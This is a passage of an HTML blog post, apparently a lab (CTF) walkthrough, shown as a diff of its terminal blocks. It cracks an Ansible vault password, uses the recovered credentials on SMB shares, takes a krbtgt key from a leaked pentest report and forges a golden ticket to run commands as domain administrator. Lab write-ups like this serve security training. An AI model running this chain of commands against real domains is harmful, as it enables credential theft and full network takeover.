-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">PS C:\&gt; </span>cat OPS\ansible\00_inventory.yml</span><br><span class="line is-out">all:</span><br><span class="line is-out">  hosts:</span><br><span class="line is-out">        web01:</span><br><span class="line is-out">          ansible_connection: winrm</span><br><span class="line is-out">          ansible_host: web01.kenocorp.lan</span><br><span class="line is-out">          ansible_password: !vault |</span><br><span class="line is-out">            $ANSIBLE_VAULT;1.1;AES256</span><br><span class="line is-out">            39623734366561663663383866653339613335656630353761343362303339626437323661646561</span><br><span class="line is-out">            3238386537366431643732613134373731656232336438350a343037623538306535636337316563</span><br><span class="line is-out">            39626664363332353637376430343262303032326537343663656465626164326461313537333830</span><br><span class="line is-out">            3761373461393164360a653930616337643337636361393938656436366535313663366165303839</span><br><span class="line is-out">            63343030323264316335326339373637366466393430343465333666316439353031</span><br><span class="line is-out">          ansible_user: pierre.durand</span><br><span class="line is-out">          ansible_winrm_operation_timeout_sec: 240</span><br><span class="line is-out">          ansible_winrm_read_timeout_sec: 320</span><br><span class="line is-out">          ansible_winrm_scheme: https</span><br><span class="line is-out">          ansible_winrm_server_cert_validation: ignore</span><br><span class="line is-out">    windows:</span><br><span class="line is-out">      hosts:</span><br><span class="line is-out">        web01: &#123;&#125;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">PS C:\&gt; </span>cat OPS\ansible\00_inventory.yml</span>
+all:
+  hosts:
+        web01:
+          ansible_connection: winrm
+          ansible_host: web01.kenocorp.lan
+          ansible_password: !vault |
+            $ANSIBLE_VAULT;1.1;AES256
+            39623734366561663663383866653339613335656630353761343362303339626437323661646561
+            3238386537366431643732613134373731656232336438350a343037623538306535636337316563
+            39626664363332353637376430343262303032326537343663656465626164326461313537333830
+            3761373461393164360a653930616337643337636361393938656436366535313663366165303839
+            63343030323264316335326339373637366466393430343465333666316439353031
+          ansible_user: pierre.durand
+          ansible_winrm_operation_timeout_sec: 240
+          ansible_winrm_read_timeout_sec: 320
+          ansible_winrm_scheme: https
+          ansible_winrm_server_cert_validation: ignore
+    windows:
+      hosts:
+        web01: &#123;&#125;</pre></div></figure>
 <h3 id="Crack-Vault"><a href="#Crack-Vault" class="headerlink" title="Crack Vault"></a>Crack Vault</h3><p>A vault blob is PBKDF2-SHA256, which <code class="nb">john</code> handles. I’ll save the blob and convert it:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>ansible2john vault.txt | tee hash</span><br><span class="line is-out">vault.txt:$ansible$0*0*9b746eaf6c88fe39a35ef057a43b039bd726adea288e76d1d72a14771eb23d85*e90ac7d37cca998ed66e516c6ae089c40022d1c52c97676df94044e36f1d9501*407b580e5cc71ec9bfd6325677d042b0022e746cedebad2da1573807a74a91d6</span><br><span class="line is-cmd"><span class="m-prompt">$ </span>j hash</span><br><span class="line is-out">Using default input encoding: UTF-8</span><br><span class="line is-out">Loaded 1 password hash (ansible, Ansible Vault [PBKDF2-SHA256 HMAC-256 256/256 AVX2 8x])</span><br><span class="line is-out">Cost 1 (iteration count) is 10000 for all loaded hashes</span><br><span class="line is-out">Will run 4 OpenMP threads</span><br><span class="line is-out">Press &#x27;q&#x27; or Ctrl-C to abort, &#x27;h&#x27; for help, almost any other key for status</span><br><span class="line is-out">30secondstomars  (vault.txt)</span><br><span class="line is-out">1g 0:00:00:04 DONE (2026-11-08 13:07) 0.2278g/s 3221p/s 3221c/s 3221C/s diegos..souljagirl</span><br><span class="line is-out">Use the &quot;--show&quot; option to display all of the cracked passwords reliably</span><br><span class="line is-out">Session completed</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>ansible2john vault.txt | tee hash</span>
+vault.txt:$ansible$0*0*9b746eaf6c88fe39a35ef057a43b039bd726adea288e76d1d72a14771eb23d85*e90ac7d37cca998ed66e516c6ae089c40022d1c52c97676df94044e36f1d9501*407b580e5cc71ec9bfd6325677d042b0022e746cedebad2da1573807a74a91d6
+<span class="is-cmd"><span class="m-prompt">$ </span>j hash</span>
+Using default input encoding: UTF-8
+Loaded 1 password hash (ansible, Ansible Vault [PBKDF2-SHA256 HMAC-256 256/256 AVX2 8x])
+Cost 1 (iteration count) is 10000 for all loaded hashes
+Will run 4 OpenMP threads
+Press &#x27;q&#x27; or Ctrl-C to abort, &#x27;h&#x27; for help, almost any other key for status
+30secondstomars  (vault.txt)
+1g 0:00:00:04 DONE (2026-11-08 13:07) 0.2278g/s 3221p/s 3221c/s 3221C/s diegos..souljagirl
+Use the &quot;--show&quot; option to display all of the cracked passwords reliably
+Session completed</pre></div></figure>
 <p>Now we can decrypt the vault using this password</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>ansible-vault decrypt vault.txt --output -</span><br><span class="line is-out">Vault password:</span><br><span class="line is-out">Decryption successful</span><br><span class="line is-out">wp7DIjcIg9ib0JMLLbOI85qCD</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>ansible-vault decrypt vault.txt --output -</span>
+Vault password:
+Decryption successful
+wp7DIjcIg9ib0JMLLbOI85qCD</pre></div></figure>
 <p>The creds are good, and pierre.durand can read the IT share</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>nxc smb 10.253.45.11 -u pierre.durand -p &#x27;wp7DIjcIg9ib0JMLLbOI85qCD&#x27; --shares</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:kenocorp.lan) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             [+] kenocorp.lan\pierre.durand:wp7DIjcIg9ib0JMLLbOI85qCD</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             [*] Enumerated shares</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             Share           Permissions            Remark</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             -----           -----------            ------</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             ADMIN$                                 Remote Admin</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             C$                                     Default share</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             IPC$            READ                   Remote IPC</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             IT              READ</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             MGMT</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             NETLOGON        READ                   Logon server share</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             RH</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             SYSVOL          READ                   Logon server share</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc smb 10.253.45.11 -u pierre.durand -p &#x27;wp7DIjcIg9ib0JMLLbOI85qCD&#x27; --shares</span>
+SMB         10.253.45.11    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:kenocorp.lan) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.253.45.11    445    DC01             [+] kenocorp.lan\pierre.durand:wp7DIjcIg9ib0JMLLbOI85qCD
+SMB         10.253.45.11    445    DC01             [*] Enumerated shares
+SMB         10.253.45.11    445    DC01             Share           Permissions            Remark
+SMB         10.253.45.11    445    DC01             -----           -----------            ------
+SMB         10.253.45.11    445    DC01             ADMIN$                                 Remote Admin
+SMB         10.253.45.11    445    DC01             C$                                     Default share
+SMB         10.253.45.11    445    DC01             IPC$            READ                   Remote IPC
+SMB         10.253.45.11    445    DC01             IT              READ
+SMB         10.253.45.11    445    DC01             MGMT
+SMB         10.253.45.11    445    DC01             NETLOGON        READ                   Logon server share
+SMB         10.253.45.11    445    DC01             RH
+SMB         10.253.45.11    445    DC01             SYSVOL          READ                   Logon server share</pre></div></figure>
 <h2 id="Shell-as-Administrator-on-DC01"><a href="#Shell-as-Administrator-on-DC01" class="headerlink" title="Shell as Administrator on DC01"></a>Shell as Administrator on DC01</h2><h3 id="IT-Share"><a href="#IT-Share" class="headerlink" title="IT Share"></a>IT Share</h3><p>There are some documents in the Security folder inside the IT share</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>smbclient.py &#x27;kenocorp.lan/pierre.durand:wp7DIjcIg9ib0JMLLbOI85qCD@dc01&#x27;</span><br><span class="line is-out">Impacket v0.14.0.dev0+20261104.142624.0b3ef2b9 - Copyright Fortra, LLC and its affiliated companies</span><br><span class="line is-out"></span><br><span class="line is-out">Type help for list of commands</span><br><span class="line is-out"># use IT</span><br><span class="line is-out"># ls</span><br><span class="line is-out">drw-rw-rw-          0  Wed Apr 15 14:48:15 2026 .</span><br><span class="line is-out">drw-rw-rw-          0  Wed Apr 15 14:46:22 2026 ..</span><br><span class="line is-out">drw-rw-rw-          0  Wed Apr 15 14:49:20 2026 Dev</span><br><span class="line is-out">drw-rw-rw-          0  Wed Apr 15 14:49:07 2026 Helpdesk</span><br><span class="line is-out">drw-rw-rw-          0  Wed Apr 15 14:48:53 2026 Infra</span><br><span class="line is-out">drw-rw-rw-          0  Wed Apr 15 14:54:34 2026 Security</span><br><span class="line is-out"># cd Security</span><br><span class="line is-out"># ls</span><br><span class="line is-out">drw-rw-rw-          0  Wed Apr 15 14:54:34 2026 .</span><br><span class="line is-out">drw-rw-rw-          0  Wed Apr 15 14:48:15 2026 ..</span><br><span class="line is-out">-rw-rw-rw-     915566  Wed Dec 17 15:45:48 2025 anssi_supervision.pdf</span><br><span class="line is-out">-rw-rw-rw-    6156839  Sat Nov  1 20:00:16 2025 FR-FR-CNTNT-eBook-HybridCloud-WindowsServerUltimateGuide-fr-fr.pdf</span><br><span class="line is-out">-rw-rw-rw-    1222964  Wed Apr 22 13:12:33 2026 pentest_report.pdf</span><br><span class="line is-out"># mget *</span><br><span class="line is-out">[*] Downloading anssi_supervision.pdf</span><br><span class="line is-out">[*] Downloading FR-FR-CNTNT-eBook-HybridCloud-WindowsServerUltimateGuide-fr-fr.pdf</span><br><span class="line is-out">[*] Downloading pentest_report.pdf</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>smbclient.py &#x27;kenocorp.lan/pierre.durand:wp7DIjcIg9ib0JMLLbOI85qCD@dc01&#x27;</span>
+Impacket v0.14.0.dev0+20261104.142624.0b3ef2b9 - Copyright Fortra, LLC and its affiliated companies
+
+Type help for list of commands
+# use IT
+# ls
+drw-rw-rw-          0  Wed Apr 15 14:48:15 2026 .
+drw-rw-rw-          0  Wed Apr 15 14:46:22 2026 ..
+drw-rw-rw-          0  Wed Apr 15 14:49:20 2026 Dev
+drw-rw-rw-          0  Wed Apr 15 14:49:07 2026 Helpdesk
+drw-rw-rw-          0  Wed Apr 15 14:48:53 2026 Infra
+drw-rw-rw-          0  Wed Apr 15 14:54:34 2026 Security
+# cd Security
+# ls
+drw-rw-rw-          0  Wed Apr 15 14:54:34 2026 .
+drw-rw-rw-          0  Wed Apr 15 14:48:15 2026 ..
+-rw-rw-rw-     915566  Wed Dec 17 15:45:48 2025 anssi_supervision.pdf
+-rw-rw-rw-    6156839  Sat Nov  1 20:00:16 2025 FR-FR-CNTNT-eBook-HybridCloud-WindowsServerUltimateGuide-fr-fr.pdf
+-rw-rw-rw-    1222964  Wed Apr 22 13:12:33 2026 pentest_report.pdf
+# mget *
+[*] Downloading anssi_supervision.pdf
+[*] Downloading FR-FR-CNTNT-eBook-HybridCloud-WindowsServerUltimateGuide-fr-fr.pdf
+[*] Downloading pentest_report.pdf</pre></div></figure>
 <p><code class="nb">pentest_report.pdf</code> is a report from a previous engagement, and the persistence section pastes the full <code class="nb">secretsdump.py</code> output for krbtgt as a proof. The report masked the administrator password but left the krbtgt keys in full. The AES256 key is <code>a7977840e57a5e7dcf400ee05b0617e8e90c3b5b3828e86505a0d15c0f51ea59</code></p>
 <h3 id="Golden-Ticket"><a href="#Golden-Ticket" class="headerlink" title="Golden Ticket"></a>Golden Ticket</h3><p>Forging a golden ticket needs the domain SID as well:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>lookupsid.py &#x27;kenocorp.lan/pierre.durand:wp7DIjcIg9ib0JMLLbOI85qCD@10.253.45.11&#x27; 0</span><br><span class="line is-out">Impacket v0.14.0.dev0+20261104.142624.0b3ef2b9 - Copyright Fortra, LLC and its affiliated companies</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Brute forcing SIDs at 10.253.45.11</span><br><span class="line is-out">[*] StringBinding ncacn_np:10.253.45.11[\pipe\lsarpc]</span><br><span class="line is-out">[*] Domain SID is: S-1-5-21-175356196-1599867514-1195351626</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>lookupsid.py &#x27;kenocorp.lan/pierre.durand:wp7DIjcIg9ib0JMLLbOI85qCD@10.253.45.11&#x27; 0</span>
+Impacket v0.14.0.dev0+20261104.142624.0b3ef2b9 - Copyright Fortra, LLC and its affiliated companies
+
+[*] Brute forcing SIDs at 10.253.45.11
+[*] StringBinding ncacn_np:10.253.45.11[\pipe\lsarpc]
+[*] Domain SID is: S-1-5-21-175356196-1599867514-1195351626</pre></div></figure>
 <p>The krbtgt password has not been rotated since the report, so the key still signs valid tickets:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>ticketer.py -aesKey a7977840e57a5e7dcf400ee05b0617e8e90c3b5b3828e86505a0d15c0f51ea59 -domain-sid S-1-5-21-175356196-1599867514-1195351626 -domain kenocorp.lan administrator</span><br><span class="line is-out">Impacket v0.14.0.dev0+20261104.142624.0b3ef2b9 - Copyright Fortra, LLC and its affiliated companies</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Creating basic skeleton ticket and PAC Infos</span><br><span class="line is-out">[*] Customizing ticket for kenocorp.lan/administrator</span><br><span class="line is-out">[*]     PAC_LOGON_INFO</span><br><span class="line is-out">[*]     PAC_CLIENT_INFO_TYPE</span><br><span class="line is-out">[*]     EncTicketPart</span><br><span class="line is-out">[*]     EncAsRepPart</span><br><span class="line is-out">[*] Signing/Encrypting final ticket</span><br><span class="line is-out">[*]     EncTicketPart</span><br><span class="line is-out">[*]     EncASRepPart</span><br><span class="line is-out">[*] Saving/Updating ticket in administrator.ccache</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>ticketer.py -aesKey a7977840e57a5e7dcf400ee05b0617e8e90c3b5b3828e86505a0d15c0f51ea59 -domain-sid S-1-5-21-175356196-1599867514-1195351626 -domain kenocorp.lan administrator</span>
+Impacket v0.14.0.dev0+20261104.142624.0b3ef2b9 - Copyright Fortra, LLC and its affiliated companies
+
+[*] Creating basic skeleton ticket and PAC Infos
+[*] Customizing ticket for kenocorp.lan/administrator
+[*]     PAC_LOGON_INFO
+[*]     PAC_CLIENT_INFO_TYPE
+[*]     EncTicketPart
+[*]     EncAsRepPart
+[*] Signing/Encrypting final ticket
+[*]     EncTicketPart
+[*]     EncASRepPart
+[*] Saving/Updating ticket in administrator.ccache</pre></div></figure>
 <p>The ticket works against the DC:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>export KRB5CCNAME=administrator.ccache</span><br><span class="line is-cmd"><span class="m-prompt">$ </span>nxc smb dc01.kenocorp.lan --use-kcache</span><br><span class="line is-out">SMB         dc01.kenocorp.lan 445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:kenocorp.lan) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)</span><br><span class="line is-out">SMB         dc01.kenocorp.lan 445    DC01             [+] KENOCORP.LAN\administrator from ccache (Pwn3d!)</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>export KRB5CCNAME=administrator.ccache</span>
+<span class="is-cmd"><span class="m-prompt">$ </span>nxc smb dc01.kenocorp.lan --use-kcache</span>
+SMB         dc01.kenocorp.lan 445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:kenocorp.lan) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         dc01.kenocorp.lan 445    DC01             [+] KENOCORP.LAN\administrator from ccache (Pwn3d!)</pre></div></figure>
 <p>Let’s grab the root flag</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>nxc smb dc01.kenocorp.lan --use-kcache -x &#x27;type c:\users\administrator\desktop\flag.txt&#x27;</span><br><span class="line is-out">SMB         dc01.kenocorp.lan 445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:kenocorp.lan) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)</span><br><span class="line is-out">SMB         dc01.kenocorp.lan 445    DC01             [+] KENOCORP.LAN\administrator from ccache (Pwn3d!)</span><br><span class="line is-out">SMB         dc01.kenocorp.lan 445    DC01             [+] Executed command via wmiexec</span><br><span class="line is-out">SMB         dc01.kenocorp.lan 445    DC01             KENO&#123;P3nt3ster*****************&#125;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc smb dc01.kenocorp.lan --use-kcache -x &#x27;type c:\users\administrator\desktop\flag.txt&#x27;</span>
+SMB         dc01.kenocorp.lan 445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:kenocorp.lan) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         dc01.kenocorp.lan 445    DC01             [+] KENOCORP.LAN\administrator from ccache (Pwn3d!)
+SMB         dc01.kenocorp.lan 445    DC01             [+] Executed command via wmiexec
+SMB         dc01.kenocorp.lan 445    DC01             KENO&#123;P3nt3ster*****************&#125;</pre></div></figure>
 
-      </div>
-
-      <footer class="post-foot">
-        
-          <ul class="chips chips-lg"><li><a href="/tags/active-directory/">#active directory</a></li><li><a href="/tags/shadow-credentials/">#shadow credentials</a></li><li><a href="/tags/ntlm-relay/">#ntlm relay</a></li><li><a href="/tags/kenolab/">#kenolab</a></li><li><a href="/tags/adidns/">#adidns</a></li><li><a href="/tags/s4u2self/">#s4u2self</a></li><li><a href="/tags/ansible-vault/">#ansible vault</a></li><li><a href="/tags/golden-ticket/">#golden ticket</a></li></ul>
-        
-
-        
-
-        
-          <nav class="adjacent" aria-label="More posts">
-            
-            
-              <a class="adjacent-link" href="/GameMaster-Kenolab/" rel="prev" style="--h: 189">
-                <span class="adjacent-dir"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m12 19-7-7 7-7" /><path d="M19 12H5" /></svg> Older</span>
-                <span class="adjacent-title">GameMaster - Kenolab</span>
-              </a>
-            
-            
-              <a class="adjacent-link is-next" href="/HackTheBox-AD-Machines/" rel="next" style="--h: 324">
-                <span class="adjacent-dir">Newer <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M5 12h14" /><path d="m12 5 7 7-7 7" /></svg></span>
-                <span class="adjacent-title">HackTheBox AD Machines</span>
-              </a>
-            
-          </nav>
-        
-
-        
-          <section class="related">
-            <h2 class="section-label">Keep reading</h2>
-            <div class="related-grid">
-              
-                <a class="related-card" href="/ADCS-Attacks-with-Certipy/" style="--h: 298">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/adcs-attacks-with-certipy-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">ADCS Attacks with Certipy</span>
-                  <time datetime="2026-11-29T17:55:39.000Z">Nov 29, 2026</time>
-                </a>
-              
-                <a class="related-card" href="/SugarCrash-Kenolab/" style="--h: 204">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/sugarcrash-kenolab-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">SugarCrash - Kenolab</span>
-                  <time datetime="2026-12-19T21:01:24.000Z">Dec 19, 2026</time>
-                </a>
-              
-                <a class="related-card" href="/GameMaster-Kenolab/" style="--h: 189">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/gamemaster-kenolab-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">GameMaster - Kenolab</span>
-                  <time datetime="2026-11-18T22:46:44.000Z">Nov 18, 2026</time>
-                </a>
-              
-            </div>
-          </section>
-        
-
